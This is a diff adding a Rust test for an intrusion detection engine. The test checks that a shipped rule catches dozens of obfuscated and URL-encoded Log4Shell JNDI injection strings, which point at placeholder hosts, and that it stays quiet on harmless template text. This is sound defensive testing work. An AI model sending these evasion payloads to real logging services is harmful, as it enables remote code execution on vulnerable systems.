@@ -121,6 +121,76 @@ fn shell_tokens_inside_encrypted_data_raise_nothing() {
     assert!(out.is_empty(), "false positives: {:#?}", out.iter().map(|a| a.summary()).collect::<Vec<_>>());
 }
 
+/// Alerts of the shipped rules for one TCP payload.
+fn shipped_on(payload: &[u8]) -> Vec<String> {
+    let set = load_rules(&[shipped_rules()], &DetectConfig::default().vars).unwrap();
+    let mut engine = Engine::new(&DetectConfig::default(), set).unwrap();
+    let base = tls_hello(0.0, "203.0.113.9", "10.0.0.10", ids_net::tls::build_client_hello(None, &[], 0));
+    let p = Packet { dst_port: 9200, app: AppLayer::None, payload: payload.to_vec(), ..base };
+    let mut out = Vec::new();
+    engine.process_packet(&p, &mut out);
+    out.into_iter().map(|a| a.rule_id).collect()
+}
+
+#[test]
+fn log4shell_in_disguise() {
+    let attacks = [
+        r#"${jndi:ldap://e/a}"#,
+        r#"${JnDi:ldap://e/a}"#,
+        r#"${ jndi:ldap://e/a}"#,
+        r#"${${lower:j}ndi:ldap://e/a}"#,
+        r#"${${lower:j}${lower:n}di:ldap://e/a}"#,
+        r#"${j${::-n}di:rmi://e/a}"#,
+        r#"${jn${lower:d}i:ldap://e/a}"#,
+        r#"${jnd${upper:i}:ldap://e/a}"#,
+        r#"${jnd${upper:ı}:ldap://e/a}"#,
+        r#"${${::-j}${::-n}${::-d}${::-i}:${::-l}${::-d}${::-a}${::-p}://e/a}"#,
+        r#"${${::-j}ndi:rmi://e/a}"#,
+        r#"${${env:NaN:-j}ndi${env:NaN:-:}${env:NaN:-l}dap${env:NaN:-:}//e/a}"#,
+        r#"${${lower:jndi}:${lower:rmi}://e/a}"#,
+        r#"${${lower:jn}di:ldap://e/a}"#,
+        r#"${${lower:${lower:jndi}}:${lower:rmi}://e/a}"#,
+        r#"${${lower:${upper:${lower:j}}}ndi:ldap://e/a}"#,
+        r#"${j${k8s:k5:-ND}i${sd:k5:-:}ldap://e/a}"#,
+        r#"${${date:'j'}${date:'n'}${date:'d'}${date:'i'}:ldap://e/a}"#,
+        r#"${jndi${lower::}ldap://e/a}"#,
+        r#"${j${}ndi:ldap://e/a}"#,
+        r#"${${env:{:-j}ndi:ldap://e/a}"#,
+        r#"${${::-{x}jndi:ldap://e/a}"#,
+        r#"%24%7Bjndi:ldap://e/a%7D"#,
+        r#"%24%7bjndi%3Aldap%3A%2F%2Fe%2Fa%7d"#,
+        r#"$%7Bjndi:ldap://e/a}"#,
+        r#"%24%7B%24%7Blower:j%7Dndi:ldap://e/a%7D"#,
+        r#"%24%7B%24%7B::-j%7D%24%7B::-n%7D%24%7B::-d%7D%24%7B::-i%7D%3Aldap://e/a%7D"#,
+    ];
+    for a in attacks {
+        for text in [a.to_string(), format!("GET /?x={a} HTTP/1.1\r\nHost: a\r\n\r\n")] {
+            assert!(shipped_on(text.as_bytes()).contains(&"NET-1014".to_string()), "missed {text}");
+        }
+    }
+    let harmless = [
+        r#"echo ${HOME}/bin:${PATH}"#,
+        r#"const s = `${name}: ${value}`;"#,
+        r#"`${obj.join(",")} ${index}: done`"#,
+        r#"${spring.datasource.url:jdbc:mysql://db/app}"#,
+        r#"${jndi.properties}"#,
+        r#"java:comp/env jndi:ldap is documented here"#,
+        r#"${json}${node}${data}${id}: text"#,
+        r#"${project.version}"#,
+        r#"#{jndi:ldap}"#,
+        r#"$(jndi:ldap)"#,
+        r#"price=$5 {jndi: yes}"#,
+        r#"a%24b=1&c%7Bd=jndi"#,
+        r#""${jnd}i: x""#,
+        r#"`${j}${n}${d}${i}: x`"#,
+        r#"<a href="%24%7Bbase%7D">jndi: docs</a>"#,
+        r#"$ { jndi:ldap }"#,
+    ];
+    for text in harmless {
+        assert!(!shipped_on(text.as_bytes()).contains(&"NET-1014".to_string()), "false alarm for {text}");
+    }
+}
+
 /// Each name is queried by a fresh source, so thresholds do not interfere.
 fn dns_alerts(names: &[&str]) -> Vec<String> {
     let cfg = DetectConfig::default();
